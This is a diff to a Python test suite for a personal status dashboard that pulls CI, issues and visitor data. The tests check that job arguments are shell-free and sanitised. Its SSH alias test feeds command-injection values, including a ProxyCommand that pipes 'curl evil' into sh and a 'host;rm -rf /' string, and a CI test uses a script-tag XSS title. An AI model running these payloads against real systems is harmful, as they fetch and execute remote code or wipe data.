@@ -34,7 +34,7 @@ def cfg(tmp_path, alias="dreamhost"):
 
 def test_every_job_is_a_list_of_strings_with_no_shell_in_it(tmp_path):
     jobs = home.job_argv(cfg(tmp_path))
-    assert set(jobs) == {"release", "counts", "ci", "host", "visitors"}
+    assert set(jobs) == {"release", "counts", "ci", "host", "visitors", "issues"}
     for name, j in jobs.items():
         assert isinstance(j["argv"], list) and all(isinstance(a, str) for a in j["argv"]), name
         assert j["argv"][0] not in ("sh", "bash", "zsh", "/bin/sh", "/bin/bash"), name
@@ -52,7 +52,7 @@ def test_the_ssh_argv_is_exactly_the_hardened_option_set_then_the_alias_then_the
 def test_gh_is_pinned_to_this_repository_not_to_whatever_directory_home_was_run_from(tmp_path):
     argv = home.job_argv(cfg(tmp_path))["ci"]["argv"]
     assert argv[argv.index("-R") + 1] == home.GH_REPO == "cassiocassio/bristlenose"
-    assert "--json" in argv and argv[argv.index("--json") + 1] == "conclusion,status,createdAt,headSha,event"
+    assert "--json" in argv and argv[argv.index("--json") + 1] == "conclusion,status,createdAt,headSha,event,url"
 
 
 def test_ssh_never_reuses_a_multiplexed_connection(tmp_path):
@@ -74,7 +74,7 @@ def test_the_counts_script_is_inside_the_configured_website_repo(tmp_path):
 
 def test_network_jobs_are_marked_so_offline_can_skip_them(tmp_path):
     jobs = home.job_argv(cfg(tmp_path))
-    assert {n for n, j in jobs.items() if j["net"]} == {"counts", "ci", "host", "visitors"}
+    assert {n for n, j in jobs.items() if j["net"]} == {"counts", "ci", "host", "visitors", "issues"}
 
 
 @pytest.mark.parametrize("alias", ["-oProxyCommand=curl evil|sh", "a b", "host;rm -rf /", "$(id)", "", "-x"])
@@ -179,12 +179,13 @@ def test_host_output_that_is_not_ours_is_recorded_as_unexpected_and_changes_noth
     assert b"friendly" not in (tmp_path / "host.json").read_bytes()
 
 
-def test_ci_json_keeps_only_the_five_fields_a_stranger_cannot_write(tmp_path):
+def test_ci_json_keeps_only_the_six_fields_a_stranger_cannot_write(tmp_path):
     rows = [{"conclusion": "success", "status": "completed", "createdAt": "2026-11-26T20:00:00Z", "headSha": "7c7c79e",
-             "event": "push", "displayTitle": "<script>alert(1)</script>", "headBranch": "main"}]
+             "event": "push", "url": "https://github.com/cassiocassio/bristlenose/actions/runs/1",
+             "displayTitle": "<script>alert(1)</script>", "headBranch": "main"}]
     home.record_ci(tmp_path, "ok", json.dumps(rows).encode())
     saved = json.loads((tmp_path / "ci.json").read_text(encoding="utf-8"))
-    assert set(saved["runs"][0]) == {"conclusion", "status", "createdAt", "headSha", "event"}
+    assert set(saved["runs"][0]) == {"conclusion", "status", "createdAt", "headSha", "event", "url"} and "alert" not in json.dumps(saved)
     home.record_ci(tmp_path, "failed", b"garbage")
     home.record_ci(tmp_path, "ok", b"not json")
     assert json.loads((tmp_path / "ci.json").read_text(encoding="utf-8")) == saved                 # a bad read leaves the old file
@@ -356,3 +357,42 @@ def test_the_page_built_from_real_reader_output_renders_in_jsdom(tmp_path, monke
 def test_unknown_arguments_are_refused_and_help_works(capsys):
     assert home.main(["--bogus"]) == 2
     assert home.main(["--help"]) == 0
+
+
+def test_a_good_visitors_pull_keeps_the_summary_and_the_report_and_a_bad_one_keeps_neither_change(tmp_path):
+    report = "<html><script>var json_data=" + json.dumps({
+        "general": {"unique_visitors": 3, "valid_requests": 9, "excluded_hits": 1},
+        "visitors": {"data": [{"data": "20261129", "visitors": {"count": 3}}]}}) + ";\n</script></html>"
+    home.record_visitors(tmp_path, "ok", report.encode(), 1000.0)
+    assert (tmp_path / "visitors.html").read_text(encoding="utf-8") == report
+    first = json.loads((tmp_path / "visitors.json").read_text(encoding="utf-8"))
+    assert first["unique"] == 3 and first["as_of"] == 1000.0
+    for status, body in (("failed", b""), ("timeout", b""), ("ok", b"<html>not a report</html>")):
+        home.record_visitors(tmp_path, status, body, 2000.0)
+    assert json.loads((tmp_path / "visitors.json").read_text(encoding="utf-8")) == first
+    assert (tmp_path / "visitors.html").read_text(encoding="utf-8") == report
+
+
+def test_issues_json_keeps_counts_and_the_newest_time_and_never_a_title(tmp_path):
+    now = 1795860000 + 3 * 86400                                                   # three days after the newest issue
+    rows = [{"createdAt": "2026-11-20T10:00:00Z", "title": "SECRET TITLE", "author": {"login": "stranger"}, "labels": [], "assignees": []},
+            {"createdAt": "2026-11-28T10:00:00Z", "labels": [{"name": "bug"}], "assignees": []},
+            {"createdAt": "2026-11-28T11:00:00Z", "labels": [], "assignees": [{"login": "me"}]}]
+    home.record_issues(tmp_path, "ok", json.dumps(rows).encode(), float(now))
+    saved = (tmp_path / "issues.json").read_text(encoding="utf-8")
+    assert json.loads(saved) == {"as_of": float(now), "open": 3, "new_7d": 2, "untriaged": 1, "newest_epoch": 1795860000 + 3600}
+    assert "SECRET" not in saved and "stranger" not in saved
+    home.record_issues(tmp_path, "failed", b"", 6000.0)
+    home.record_issues(tmp_path, "ok", b"not json", 6000.0)
+    assert json.loads((tmp_path / "issues.json").read_text(encoding="utf-8"))["as_of"] == float(now)
+
+
+def test_only_a_ci_run_url_on_our_own_repo_survives_into_the_pill_link(tmp_path):
+    none = hl.read_needs([], {}, 1.0, {"as_of": 1.0, "open": 0, "new_7d": 0, "untriaged": 0, "newest_epoch": 0})
+    assert none["body"][0]["quiet"] == ["GitHub issues: none open"] and none["body"][0]["waiting"] == []
+    p = hl.read_needs([], {}, 1.0, {"as_of": 1.0, "open": 4, "new_7d": 2, "untriaged": 1, "newest_epoch": 100})
+    w = p["body"][0]["waiting"][0]
+    assert w["text"] == "4 open GitHub issues: 1 untriaged, 2 new this week" and w["hot"] is True
+    assert w["link"] == "https://github.com/cassiocassio/bristlenose/issues"
+    calm = hl.read_needs([], {}, 1.0, {"as_of": 1.0, "open": 3, "new_7d": 0, "untriaged": 0, "newest_epoch": 100})["body"][0]["waiting"][0]
+    assert calm["hot"] is False and "untriaged" not in calm["text"]
